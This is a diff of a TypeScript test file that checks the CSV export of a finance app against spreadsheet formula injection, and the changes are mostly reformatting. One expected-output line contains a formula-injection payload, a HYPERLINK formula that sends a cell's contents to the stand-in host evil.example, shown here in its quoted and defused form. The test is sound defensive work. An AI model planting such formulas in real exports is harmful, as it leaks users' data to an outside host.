@@ -34,7 +34,7 @@ const FORMULAS = [
 ]
 
 describe('a text cell', () => {
-  it.each(FORMULAS)('is made safe when it is %j', (text) => {
+  it.each(FORMULAS)('is made safe when it is %j', text => {
     const cell = csvCell(text)
     // Quoted, and the formula character is no longer the first one.
     expect(cell.startsWith('"\'')).toBe(true)
@@ -114,11 +114,20 @@ describe('a number cell', () => {
 
 describe('Reports > Transactions as CSV', () => {
   const ledger = FORMULAS.map((description, i) => ({
-    txId: `t-${i}`, type: 'expense', date: '2026-09-10T04:00:00.000Z', description, category: 'Food', account: 'Cash', amount: -(i + 1) * 100,
+    txId: `t-${i}`,
+    type: 'expense',
+    date: '2026-09-10T04:00:00.000Z',
+    description,
+    category: 'Food',
+    account: 'Cash',
+    amount: -(i + 1) * 100,
   }))
 
   it('has no text cell a spreadsheet would run', () => {
-    const { data } = Papa.parse<Record<string, string>>(transactionsToCsv(ledger), { header: true, skipEmptyLines: true })
+    const { data } = Papa.parse<Record<string, string>>(transactionsToCsv(ledger), {
+      header: true,
+      skipEmptyLines: true,
+    })
     expect(data).toHaveLength(FORMULAS.length)
     for (const row of data) {
       for (const [column, value] of Object.entries(row)) {
@@ -132,14 +141,37 @@ describe('Reports > Transactions as CSV', () => {
     const lines = transactionsToCsv(ledger).split('\r\n')
     // The amount sits after the nine text columns before it, with no quotes round it.
     expect(lines[1]).toMatch(/,"Cash","","",-100,/)
-    const { data } = Papa.parse<Record<string, string>>(transactionsToCsv(ledger), { header: true, skipEmptyLines: true })
+    const { data } = Papa.parse<Record<string, string>>(transactionsToCsv(ledger), {
+      header: true,
+      skipEmptyLines: true,
+    })
     expect(data.map(r => Number(r.amount))).toEqual(ledger.map(t => t.amount))
   })
 
   it('writes a refund and a received amount as numbers, and a missing figure as an empty cell', () => {
     const csv = transactionsToCsv([
-      { txId: 'a', type: 'transfer', date: '2026-09-10T04:00:00.000Z', description: '', category: '', fromAccount: 'A', toAccount: 'B', amount: 100, toAmount: 5800, toCurrency: 'PHP', baseAmount: -5800 },
-      { txId: 'b', type: 'expense', date: '2026-09-10T04:00:00.000Z', description: '', category: 'Food', account: 'A', amount: 5 },
+      {
+        txId: 'a',
+        type: 'transfer',
+        date: '2026-09-10T04:00:00.000Z',
+        description: '',
+        category: '',
+        fromAccount: 'A',
+        toAccount: 'B',
+        amount: 100,
+        toAmount: 5800,
+        toCurrency: 'PHP',
+        baseAmount: -5800,
+      },
+      {
+        txId: 'b',
+        type: 'expense',
+        date: '2026-09-10T04:00:00.000Z',
+        description: '',
+        category: 'Food',
+        account: 'A',
+        amount: 5,
+      },
     ])
     const [first, second] = csv.split('\r\n').slice(1)
     expect(first).toContain(',100,"","","",5800,"PHP","",-5800,"",""')
@@ -155,9 +187,19 @@ describe('Reports > Transactions as CSV', () => {
 
   it('reads back a description that only looks like a formula, whole', () => {
     const odd = ['-5% off', '+ top up', '@ Jollibee', '=> arrow', "'tis", 'a - b']
-    const { rows } = parseCSV(transactionsToCsv(odd.map((description, i) => ({
-      txId: `o-${i}`, type: 'expense', date: '2026-09-10T04:00:00.000Z', description, category: 'Food', account: 'Cash', amount: 1,
-    }))))
+    const { rows } = parseCSV(
+      transactionsToCsv(
+        odd.map((description, i) => ({
+          txId: `o-${i}`,
+          type: 'expense',
+          date: '2026-09-10T04:00:00.000Z',
+          description,
+          category: 'Food',
+          account: 'Cash',
+          amount: 1,
+        })),
+      ),
+    )
     expect(rows.map(r => r.description)).toEqual(odd)
   })
 })
@@ -190,11 +232,19 @@ describe('desktop Transactions > Export CSV', () => {
   /** Returns the text of the file it wrote. */
   function run(rows: Array<Record<string, unknown>>): string {
     const written: string[] = []
-    class FakeBlob { constructor(parts: string[]) { written.push(parts.join('')) } }
+    class FakeBlob {
+      constructor(parts: string[]) {
+        written.push(parts.join(''))
+      }
+    }
     const deps = {
       isLoanPayment: () => false,
       unfoldLoanPayment: (r: unknown) => r,
-      amountDisplay: (t: { amount: number, type?: string }) => ({ sign: t.amount < 0 || t.type === 'expense' ? MINUS : '', magnitude: Math.abs(t.amount), currency: 'PHP' }),
+      amountDisplay: (t: { amount: number; type?: string }) => ({
+        sign: t.amount < 0 || t.type === 'expense' ? MINUS : '',
+        magnitude: Math.abs(t.amount),
+        currency: 'PHP',
+      }),
       isoToDateInput: (d: string) => d.slice(0, 10),
       fmtTime: () => '12:30 PM',
       txRowWords: (t: { description?: string }) => ({ title: t.description }),
@@ -209,11 +259,16 @@ describe('desktop Transactions > Export CSV', () => {
     const js = ts.transpileModule(extract(), { compilerOptions: { target: ts.ScriptTarget.ES2022 } }).outputText
     const exportCsv = new Function(...names, `return ${js}`)(...Object.values(deps))
     exportCsv(rows, {})
-    return written[0].replace(String.fromCodePoint(0xFEFF), '')
+    return written[0].replace(String.fromCodePoint(0xfeff), '')
   }
 
   const rows = FORMULAS.map((description, i) => ({
-    date: '2026-09-10T04:00:00.000Z', type: 'expense', description, category: 'Food', account: 'Cash', amount: (i + 1) * 100,
+    date: '2026-09-10T04:00:00.000Z',
+    type: 'expense',
+    description,
+    category: 'Food',
+    account: 'Cash',
+    amount: (i + 1) * 100,
   }))
 
   it('takes its cells from the shared helper, not a copy of it', () => {
@@ -247,6 +302,8 @@ describe('desktop Transactions > Export CSV', () => {
 
   it('quotes every text cell', () => {
     const line = run(rows.slice(0, 1)).split('\r\n')[1]
-    expect(line).toBe('"2026-09-10","12:30 PM","expense","\'=HYPERLINK(""http://evil.example/?x=""&A1,""Click"")","Food","Cash","","",-100,"PHP",-100')
+    expect(line).toBe(
+      '"2026-09-10","12:30 PM","expense","\'=HYPERLINK(""http://evil.example/?x=""&A1,""Click"")","Food","Cash","","",-100,"PHP",-100',
+    )
   })
 })
